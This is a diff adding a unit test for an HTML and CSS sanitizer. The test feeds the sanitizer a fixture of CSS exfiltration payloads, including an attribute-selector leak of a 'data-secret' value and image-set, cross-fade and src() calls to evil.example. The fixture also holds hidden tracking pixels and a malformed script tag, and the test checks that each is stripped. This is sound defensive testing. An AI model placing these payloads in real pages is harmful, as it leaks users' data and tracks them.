@@ -180,7 +180,48 @@ describe("extractReadablePreview & buildSanitizedSrcdoc", () => {
 
     const srcdoc = buildSanitizedSrcdoc(preview.html, { title: preview.title });
     expect(srcdoc).toContain("default-src 'none'; style-src 'unsafe-inline'; img-src https: data:; script-src 'none'; connect-src 'none'; form-action 'none'; object-src 'none'; base-uri 'none';");
+    expect(srcdoc).toContain('<meta name="referrer" content="no-referrer">');
     expect(srcdoc).toContain("<h1>Shipping Notes</h1>");
+  });
+
+  test("blocks CSS Images 4 functions, attribute selectors, entity tracking pixels, non-void self-closing script, and supports dark theme", () => {
+    const cssAttack = `
+      <style>
+        .leak[data-secret^="a"] { background: image-set("https://evil.example/a.png" 1x); color: red; }
+        .card {
+          background-image: -webkit-image-set(url("https://evil.example/b.png") 1x);
+          list-style-image: cross-fade(url("https://evil.example/c.png"), url("https://evil.example/d.png"), 50%);
+          border-image: src("https://evil.example/e.png");
+          content: element(#secret);
+          background: https://evil.example/f.png;
+          color: #333;
+        }
+        /*/*nested/*comment*/*/ .nested { color: blue; }
+      </style>
+      <div class="card" style="background-image: image-set('https://evil.example/inline.png' 1x); padding: 8px;">OK</div>
+      <img src="https://track.example.com/ent.gif" width="&#49;" height="&#49;">
+      <img src="https://track.example.com/ent-style.gif" style="&#100;isplay: none !important">
+      <img src="https://track.example.com/op.gif" style="opacity: 0 !important">
+      <img src="https://track.example.com/unitless.gif" style="width: 0; height: 0">
+      <script/>alert("never-rendered")</script>
+    `;
+    const res = sanitizeHtml(cssAttack, { allowStyleTags: true, allowInlineStyle: true });
+    const allCss = res.styles.join("\n");
+    expect(allCss).not.toContain("[data-secret");
+    expect(allCss).not.toContain("image-set(");
+    expect(allCss).not.toContain("cross-fade(");
+    expect(allCss).not.toContain("src(");
+    expect(allCss).not.toContain("element(");
+    expect(allCss).not.toContain("evil.example");
+    expect(allCss).toContain("color: #333");
+    expect(allCss).toContain(".nested { color: blue }");
+    expect(res.html).toContain('style="padding: 8px"');
+    expect(res.html).not.toContain("track.example.com");
+    expect(res.html).not.toContain("never-rendered");
+
+    const darkDoc = buildSanitizedSrcdoc("<p>Night</p>", { theme: "dark" });
+    expect(darkDoc).toContain('<html lang="en" class="dark">');
+    expect(darkDoc).toContain('<meta name="referrer" content="no-referrer">');
   });
 
   test("synthesizes a metadata fallback summary when static body is thin", () => {
